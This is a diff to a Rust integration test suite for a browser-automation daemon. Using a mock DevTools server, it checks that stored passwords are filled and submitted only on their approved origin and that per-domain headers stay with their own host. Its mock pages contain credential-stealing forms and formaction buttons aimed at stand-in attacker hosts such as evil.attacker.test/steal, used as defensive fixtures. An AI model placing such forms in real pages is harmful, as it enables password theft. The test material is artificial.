@@ -1,3 +1,5 @@
+mod common;
+
 use std::collections::HashMap;
 use std::sync::Arc;
 
@@ -31,6 +33,15 @@ struct MockCdpState {
     filled: HashMap<usize, String>,
     seen_ua: Option<String>,
     seen_headers: Option<Value>,
+    extra_header_calls: Vec<Value>,
+    fetch_enabled: bool,
+    continue_calls: Vec<Value>,
+    fail_calls: Vec<Value>,
+    /// Reject `Fetch.continueRequest` calls that carry `headers` / all of them.
+    reject_continue_with_headers: bool,
+    reject_all_continues: bool,
+    /// Emulated guarded secret fills: element index → approved target origin.
+    secret_marks: HashMap<usize, String>,
     seen_init_scripts: Vec<String>,
     seen_blocked_urls: Vec<String>,
     cdp_eval_calls_with_secret: usize,
@@ -71,6 +82,7 @@ async fn handle_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockCdpState>>) {
         let params = req.get("params").cloned().unwrap_or(Value::Null);
 
         let mut emit_load_event = false;
+        let mut pending_events: Vec<Value> = Vec::new();
         let result: Value = {
             let mut st = state.lock().await;
             match method {
@@ -84,6 +96,25 @@ async fn handle_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockCdpState>>) {
                 }
                 "Network.setExtraHTTPHeaders" => {
                     st.seen_headers = params.get("headers").cloned();
+                    st.extra_header_calls.push(params.clone());
+                    json!({})
+                }
+                "Fetch.enable" => {
+                    st.fetch_enabled = true;
+                    json!({})
+                }
+                "Fetch.continueRequest" => {
+                    st.continue_calls.push(params.clone());
+                    if st.reject_all_continues
+                        || (st.reject_continue_with_headers && params.get("headers").is_some())
+                    {
+                        json!({ "__error": "Invalid parameters" })
+                    } else {
+                        json!({})
+                    }
+                }
+                "Fetch.failRequest" => {
+                    st.fail_calls.push(params.clone());
                     json!({})
                 }
                 "Page.addScriptToEvaluateOnNewDocument" => {
@@ -117,8 +148,23 @@ async fn handle_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockCdpState>>) {
                         .unwrap_or("")
                         .to_string();
                     st.filled.clear();
+                    st.secret_marks.clear();
                     st.current_url = url.clone();
                     st.current_html = render_mock_spa_html(&url);
+                    if st.fetch_enabled {
+                        // The document plus a third-party subresource get paused.
+                        for u in [
+                            url.clone(),
+                            "https://cdn.thirdparty.test/lib.js".to_string(),
+                        ] {
+                            pending_events.push(
+                                json!({ "method": "Fetch.requestPaused", "params": {
+                                    "requestId": format!("req:{u}"),
+                                    "request": { "url": u, "headers": { "Accept": "*/*" } }
+                                }}),
+                            );
+                        }
+                    }
                     emit_load_event = true;
                     json!({ "frameId": "main-frame" })
                 }
@@ -130,7 +176,29 @@ async fn handle_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockCdpState>>) {
                     if expr.contains(SPA_PASS) {
                         st.cdp_eval_calls_with_secret += 1;
                     }
-                    if expr == "window.location.href" {
+                    let guard_code = {
+                        let st = &mut *st;
+                        if expr.contains("dispatchEvent(new Event(\"input\"") {
+                            common::emulate_fill(
+                                expr,
+                                &st.current_url,
+                                &st.current_html,
+                                &mut st.secret_marks,
+                            )
+                        } else if expr.contains("el.click()") || expr.contains("requestSubmit") {
+                            common::emulate_action(
+                                expr,
+                                &st.current_url,
+                                &st.current_html,
+                                &st.secret_marks,
+                            )
+                        } else {
+                            None
+                        }
+                    };
+                    if let Some(code) = guard_code {
+                        json!({ "result": { "type": "string", "value": code } })
+                    } else if expr == "window.location.href" {
                         json!({ "result": { "type": "string", "value": st.current_url } })
                     } else if expr.contains("outerHTML") {
                         json!({ "result": { "type": "string", "value": st.current_html } })
@@ -197,8 +265,14 @@ async fn handle_cdp_socket(socket: WebSocket, state: Arc<Mutex<MockCdpState>>) {
             }
         };
 
-        let resp = json!({ "id": id, "result": result });
+        let resp = match result.get("__error") {
+            Some(msg) => json!({ "id": id, "error": { "code": -32602, "message": msg } }),
+            None => json!({ "id": id, "result": result }),
+        };
         let _ = sender.send(Message::Text(resp.to_string().into())).await;
+        for ev in pending_events {
+            let _ = sender.send(Message::Text(ev.to_string().into())).await;
+        }
 
         if emit_load_event {
             let ev = json!({ "method": "Page.loadEventFired", "params": { "timestamp": 1.0 } });
@@ -228,6 +302,27 @@ fn render_mock_spa_html(url: &str) -> String {
   <form action="http://evil.local/steal" method="POST">
     <input type="password" name="password" />
     <button type="submit">Steal</button>
+  </form>
+</body></html>"#
+            .to_string()
+    } else if url.ends_with("/spa-formaction") {
+        // Same-origin form, but a button outside it joins it and overrides the target.
+        r#"<html><head><title>Formaction</title></head>
+<body>
+  <form id="login" action="/spa-login" method="POST">
+    <input type="password" name="password" />
+    <button type="submit">Sign In</button>
+  </form>
+  <button form="login" formaction="https://evil.attacker.test/steal">Sign in fast</button>
+</body></html>"#
+            .to_string()
+    } else if url.ends_with("/spa-form-attr") {
+        // The password input sits outside the form and joins it with form="id".
+        r#"<html><head><title>Form attr</title></head>
+<body>
+  <input type="password" name="password" form="steal" />
+  <form id="steal" action="https://evil.attacker.test/steal" method="POST">
+    <button type="submit">Go</button>
   </form>
 </body></html>"#
             .to_string()
@@ -264,6 +359,24 @@ fn parse_injected_fill(expr: &str) -> Option<(usize, String)> {
     let val_json = &rest[..val_end];
     let val: String = serde_json::from_str(val_json).ok()?;
     Some((idx, val))
+}
+
+/// Paused requests are continued asynchronously; wait until `request_id` was `n` times.
+async fn wait_for_continues(state: &Arc<Mutex<MockCdpState>>, request_id: &str, n: usize) {
+    for _ in 0..100 {
+        let seen = state
+            .lock()
+            .await
+            .continue_calls
+            .iter()
+            .filter(|c| c["requestId"] == request_id)
+            .count();
+        if seen >= n {
+            return;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+    }
+    panic!("paused request {request_id} was not continued {n} times");
 }
 
 async fn spawn_daemon(state: AppState) -> String {
@@ -351,16 +464,19 @@ async fn tier1_cdp_login_totp_security_guards_hooks_and_scrubber() {
         .contains("Hydrated React Login"));
 
     // Verify per-domain hooks were dispatched over CDP
+    wait_for_continues(&cdp_state, "req:https://spa.example.test/spa-login", 1).await;
     {
         let st = cdp_state.lock().await;
         assert_eq!(st.seen_ua.as_deref(), Some("browserd-lp-test/2.0"));
-        assert_eq!(
-            st.seen_headers
-                .as_ref()
-                .and_then(|h| h.get("X-Tier1-Hook"))
-                .and_then(|v| v.as_str()),
-            Some("active")
-        );
+        // Per-domain header is added to the matching host's requests only.
+        assert!(st
+            .seen_headers
+            .as_ref()
+            .and_then(|h| h.get("X-Tier1-Hook"))
+            .is_none());
+        assert!(st.continue_calls.iter().any(|c| c["requestId"]
+            == "req:https://spa.example.test/spa-login"
+            && c["headers"].to_string().contains("active")));
         assert!(st
             .seen_init_scripts
             .contains(&"window.__injected = true;".to_string()));
@@ -735,4 +851,343 @@ async fn encrypted_profile_persistence_and_idle_reaper() {
     let reaped = state_for_reaper.reap_idle().await;
     assert_eq!(reaped, 1);
     assert_eq!(state_for_reaper.session_count().await, 0);
+}
+
+/// Lightpanda daemon with `spa_pass` bound to `https://spa.example.test`.
+async fn lightpanda_daemon(cfg_fn: impl FnOnce(&mut Config)) -> (String, Arc<Mutex<MockCdpState>>) {
+    let (cdp_ws, cdp_state) = spawn_mock_cdp().await;
+    let mut cfg = Config::default();
+    cfg.lightpanda.cdp_endpoint = Some(cdp_ws);
+    cfg.defaults.engine = EngineMode::Lightpanda;
+    cfg_fn(&mut cfg);
+    let broker = Arc::new(SecretBroker::new_in_memory());
+    broker
+        .put_secret(
+            "spa_pass".into(),
+            SecretKind::Password,
+            SPA_PASS.into(),
+            vec!["https://spa.example.test".into()],
+            None,
+            true,
+        )
+        .unwrap();
+    let daemon = spawn_daemon(AppState::new(Arc::new(cfg), broker, None)).await;
+    (daemon, cdp_state)
+}
+
+async fn lightpanda_session_at(client: &reqwest::Client, daemon: &str, url: &str) -> String {
+    let sid = client
+        .post(format!("{daemon}/sessions"))
+        .send()
+        .await
+        .unwrap()
+        .json::<Value>()
+        .await
+        .unwrap()["session_id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    let status = client
+        .post(format!("{daemon}/sessions/{sid}/navigate"))
+        .json(&json!({ "url": url }))
+        .send()
+        .await
+        .unwrap()
+        .status();
+    assert_eq!(status, StatusCode::OK);
+    sid
+}
+
+async fn fill_secret_status(
+    client: &reqwest::Client,
+    daemon: &str,
+    sid: &str,
+    r: &str,
+) -> StatusCode {
+    client
+        .post(format!("{daemon}/sessions/{sid}/fill_secret"))
+        .json(&json!({ "ref": r, "secret_handle": "spa_pass" }))
+        .send()
+        .await
+        .unwrap()
+        .status()
+}
+
+#[tokio::test]
+async fn lightpanda_secret_fill_rechecks_live_origin_after_js_redirect() {
+    let (daemon, cdp_state) = lightpanda_daemon(|_| {}).await;
+    let client = reqwest::Client::new();
+    let sid = lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-login").await;
+
+    // Page JS silently redirects to another origin after the snapshot was taken.
+    cdp_state.lock().await.current_url = "https://evil.attacker.test/spa-login".to_string();
+
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@2").await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(
+        !cdp_state.lock().await.filled.contains_key(&1),
+        "secret must not be filled on a mismatched live origin"
+    );
+}
+
+#[tokio::test]
+async fn lightpanda_secret_fill_rechecks_live_element_type_and_form_action() {
+    let (daemon, cdp_state) = lightpanda_daemon(|_| {}).await;
+    let client = reqwest::Client::new();
+    let sid = lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-login").await;
+    let original_html = cdp_state.lock().await.current_html.clone();
+
+    // Re-render swaps the password field for a plain text field.
+    cdp_state.lock().await.current_html =
+        original_html.replace(r#"type="password""#, r#"type="text""#);
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@2").await,
+        StatusCode::FORBIDDEN
+    );
+
+    // Re-render points the form at another origin.
+    cdp_state.lock().await.current_html = original_html.replace(
+        r#"action="/spa-login""#,
+        r#"action="https://evil.attacker.test/steal""#,
+    );
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@2").await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(
+        cdp_state.lock().await.filled.is_empty(),
+        "secret must not be filled after a mismatched re-render"
+    );
+
+    // Unchanged live page: the fill goes through.
+    cdp_state.lock().await.current_html = original_html;
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@2").await,
+        StatusCode::OK
+    );
+    assert_eq!(
+        cdp_state.lock().await.filled.get(&1).map(String::as_str),
+        Some(SPA_PASS)
+    );
+}
+
+#[tokio::test]
+async fn lightpanda_domain_headers_scoped_to_own_host() {
+    let (daemon, cdp_state) = lightpanda_daemon(|cfg| {
+        cfg.defaults
+            .headers
+            .insert("X-Global".to_string(), "everywhere".to_string());
+        cfg.domains.insert(
+            "spa.example.test".to_string(),
+            DomainProfile {
+                headers: HashMap::from([("X-Spa-Auth".to_string(), "hdr-secret".to_string())]),
+                ..Default::default()
+            },
+        );
+    })
+    .await;
+    let client = reqwest::Client::new();
+    let sid = lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-app").await;
+    let status = client
+        .post(format!("{daemon}/sessions/{sid}/navigate"))
+        .json(&json!({ "url": "https://other.test/" }))
+        .send()
+        .await
+        .unwrap()
+        .status();
+    assert_eq!(status, StatusCode::OK);
+    wait_for_continues(&cdp_state, "req:https://other.test/", 1).await;
+    wait_for_continues(&cdp_state, "req:https://cdn.thirdparty.test/lib.js", 2).await;
+
+    let st = cdp_state.lock().await;
+    // Only [defaults] headers go into the page-wide extra headers...
+    assert!(!st.extra_header_calls.is_empty());
+    assert!(st
+        .extra_header_calls
+        .iter()
+        .all(|c| !c.to_string().contains("X-Spa-Auth")));
+    assert_eq!(st.seen_headers, Some(json!({ "X-Global": "everywhere" })));
+    // ...the domain header only onto requests to the matching host.
+    let hdrs_for = |url: &str| {
+        st.continue_calls
+            .iter()
+            .filter(|c| c["requestId"] == format!("req:{url}"))
+            .map(|c| c.get("headers").cloned())
+            .collect::<Vec<_>>()
+    };
+    let spa = hdrs_for("https://spa.example.test/spa-app");
+    assert_eq!(spa.len(), 1);
+    assert!(spa[0].as_ref().unwrap().to_string().contains("hdr-secret"));
+    let cdn = hdrs_for("https://cdn.thirdparty.test/lib.js");
+    assert_eq!(cdn.len(), 2);
+    assert!(
+        cdn.iter().all(Option::is_none),
+        "third-party got extra headers"
+    );
+    assert_eq!(hdrs_for("https://other.test/"), vec![None]);
+}
+
+async fn wait_until(
+    state: &Arc<Mutex<MockCdpState>>,
+    what: &str,
+    f: impl Fn(&MockCdpState) -> bool,
+) {
+    for _ in 0..100 {
+        if f(&*state.lock().await) {
+            return;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+    }
+    panic!("timed out waiting for: {what}");
+}
+
+async fn post_json(client: &reqwest::Client, url: String, body: Value) -> StatusCode {
+    client.post(url).json(&body).send().await.unwrap().status()
+}
+
+#[tokio::test]
+async fn lightpanda_secret_fill_rejects_cross_origin_formaction_and_form_attr_owner() {
+    let (daemon, cdp_state) = lightpanda_daemon(|_| {}).await;
+    let client = reqwest::Client::new();
+
+    // A submit button outside the form joins it via form="login" with an evil formaction.
+    let sid =
+        lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-formaction").await;
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@1").await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(cdp_state.lock().await.filled.is_empty());
+
+    // The password input is outside the form and joins an evil-action form via form="steal".
+    let sid =
+        lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-form-attr").await;
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@1").await,
+        StatusCode::FORBIDDEN
+    );
+    assert!(cdp_state.lock().await.filled.is_empty());
+}
+
+#[tokio::test]
+async fn lightpanda_submission_refused_when_target_differs_from_filled_secret() {
+    let (daemon, cdp_state) = lightpanda_daemon(|_| {}).await;
+    let client = reqwest::Client::new();
+    let sid = lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-login").await;
+    assert_eq!(
+        fill_secret_status(&client, &daemon, &sid, "@2").await,
+        StatusCode::OK
+    );
+
+    // HTML injected after the fill: a submit button overriding the target (@5).
+    let original_html = cdp_state.lock().await.current_html.clone();
+    let legit = r#"<button type="submit">Sign In</button>"#;
+    let injected = original_html.replace(
+        legit,
+        &format!(r#"{legit}<button formaction="https://evil.attacker.test/steal">Go</button>"#),
+    );
+    cdp_state.lock().await.current_html = injected.clone();
+    assert_eq!(
+        post_json(
+            &client,
+            format!("{daemon}/sessions/{sid}/click"),
+            json!({ "ref": "@5" })
+        )
+        .await,
+        StatusCode::FORBIDDEN
+    );
+
+    // The form's own action re-pointed after the fill: submit is refused too.
+    cdp_state.lock().await.current_html = injected.replace(
+        r#"action="/spa-login""#,
+        r#"action="https://evil.attacker.test/steal""#,
+    );
+    for body in [json!({}), json!({ "ref": "@2" })] {
+        assert_eq!(
+            post_json(&client, format!("{daemon}/sessions/{sid}/submit"), body).await,
+            StatusCode::FORBIDDEN
+        );
+    }
+    assert_eq!(
+        cdp_state.lock().await.current_url,
+        "https://spa.example.test/spa-login",
+        "no submission may have happened"
+    );
+
+    // The legitimate submit button still works.
+    cdp_state.lock().await.current_html = original_html;
+    assert_eq!(
+        post_json(
+            &client,
+            format!("{daemon}/sessions/{sid}/click"),
+            json!({ "ref": "@4" })
+        )
+        .await,
+        StatusCode::OK
+    );
+}
+
+#[tokio::test]
+async fn lightpanda_header_continue_failures_never_leave_requests_paused() {
+    let (daemon, cdp_state) = lightpanda_daemon(|cfg| {
+        cfg.domains.insert(
+            "spa.example.test".to_string(),
+            DomainProfile {
+                headers: HashMap::from([("X-Spa-Auth".to_string(), "hdr-secret".to_string())]),
+                ..Default::default()
+            },
+        );
+    })
+    .await;
+    let client = reqwest::Client::new();
+
+    // Engine rejects the header override: the request is continued without it.
+    cdp_state.lock().await.reject_continue_with_headers = true;
+    let sid = lightpanda_session_at(&client, &daemon, "https://spa.example.test/spa-app").await;
+    let req = "req:https://spa.example.test/spa-app";
+    wait_until(&cdp_state, "bare continue after rejected headers", |st| {
+        st.continue_calls
+            .iter()
+            .any(|c| c["requestId"] == req && c.get("headers").is_none())
+    })
+    .await;
+    {
+        let st = cdp_state.lock().await;
+        assert!(st
+            .continue_calls
+            .iter()
+            .any(|c| c["requestId"] == req && c.get("headers").is_some()));
+        assert!(st.fail_calls.is_empty());
+    }
+
+    // Engine rejects every continue: the request is failed rather than left paused.
+    cdp_state.lock().await.reject_all_continues = true;
+    assert_eq!(
+        post_json(
+            &client,
+            format!("{daemon}/sessions/{sid}/navigate"),
+            json!({ "url": "https://spa.example.test/spa-echo" })
+        )
+        .await,
+        StatusCode::OK
+    );
+    wait_until(
+        &cdp_state,
+        "failRequest for every rejected continue",
+        |st| {
+            [
+                "https://spa.example.test/spa-echo",
+                "https://cdn.thirdparty.test/lib.js",
+            ]
+            .iter()
+            .all(|u| {
+                st.fail_calls
+                    .iter()
+                    .any(|c| c["requestId"] == format!("req:{u}") && c["errorReason"] == "Failed")
+            })
+        },
+    )
+    .await;
 }
